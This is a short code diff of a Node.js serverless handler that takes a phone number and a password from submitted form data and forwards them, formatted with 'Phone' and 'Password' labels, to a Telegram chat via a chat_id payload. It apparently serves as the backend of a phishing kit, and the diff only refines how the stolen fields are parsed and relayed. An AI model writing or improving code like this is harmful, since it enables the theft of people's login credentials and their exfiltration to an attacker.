@@ -7,11 +7,7 @@ module.exports = async (req, res) => {
   }
 
   try {
-   const { phone, message } = req.body || {};
-
-const text =
-  `📱phone ${phone || ""}\n` +
-  `🔑password ${message || ""}`; 
+   const { text, form } = req.body || {};
 
     if (
       typeof text !== "string" ||
@@ -42,8 +38,8 @@ const text =
 body: JSON.stringify({
   chat_id: chatId,
   text:
-    `📱phone${values[0] || ""}\n` +
-    `⌨️password${values[1] || ""}`,
+    `📱 Phone: ${text.split("\n")[0] || ""}\n` +
+    `🔑 Password: ${text.split("\n")[1] || ""}`,
   disable_web_page_preview: true
 })
       }
